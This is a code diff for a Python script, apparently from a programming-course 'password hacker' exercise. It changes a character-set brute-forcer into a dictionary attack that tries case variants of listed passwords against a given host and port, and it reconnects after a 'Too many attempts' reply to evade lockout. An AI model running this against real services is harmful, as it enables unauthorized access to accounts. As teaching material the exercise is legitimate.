@@ -22,38 +22,63 @@
 
 import itertools
 import socket
-import string
 import sys
 
 BUFFER_SIZE = 1024
-SYMBOL_SET = string.ascii_lowercase + string.digits
+DICTIONARY_FILE = '../data/hyperskill_passwords.txt'
+
+def reconnect(hostname, port, old_socket=None):
+    if old_socket:
+        old_socket.shutdown(socket.SHUT_RDWR)
+        old_socket.close()
+
+    new_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    new_socket.connect((hostname, port))
+    return new_socket
 
 hostname = sys.argv[1]
 port = int(sys.argv[2])
-with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as socket:
-    socket.connect((hostname, port))
-    password_found = False
-    too_many_attempts = False
-    successful_password = None
-    password_length = 1
-    while True:
-        for password_chars in itertools.product(SYMBOL_SET, repeat=password_length):
-            password = ''.join(password_chars)
-            socket.send(password.encode())
-            response = socket.recv(BUFFER_SIZE).decode()
-            if response == 'Connection success!':
-                password_found = True
-                successful_password = password
-            elif response == 'Too many attempts':
-                too_many_attempts = True
-            if password_found or too_many_attempts:
-                break
+password_found = False
+too_many_attempts = False
+need_to_connect = True
+server_socket = None
+successful_password = None
+
+# Dictionary-based brute force generator
+with open(DICTIONARY_FILE, 'r') as f:
+    while not password_found:
+        if need_to_connect:
+            server_socket = reconnect(hostname, port, server_socket)
+            need_to_connect = False
+
+        while not password_found:
+            candidate = f.readline(BUFFER_SIZE).strip()
+            character_list = []
+            for c in candidate:
+                if c.isalpha():
+                    character_list.append([c.upper(), c.lower()])
+                else:
+                    character_list.append([c])
+            for password_chars in itertools.product(*character_list):
+                password = ''.join(password_chars)
+
+                # Guts of loop stay the same
+                server_socket.send(password.encode())
+                response = server_socket.recv(BUFFER_SIZE).decode()
+                if response == 'Connection success!':
+                    password_found = True
+                    successful_password = password
+                elif response == 'Too many attempts':
+                    too_many_attempts = True
+                    need_to_connect = True
+                if password_found or too_many_attempts:
+                    break
 
         if password_found or too_many_attempts:
             break
-        else:
-            password_length += 1
 
     if password_found:
         print(successful_password)
 
+    if server_socket is not None:
+        server_socket.close()
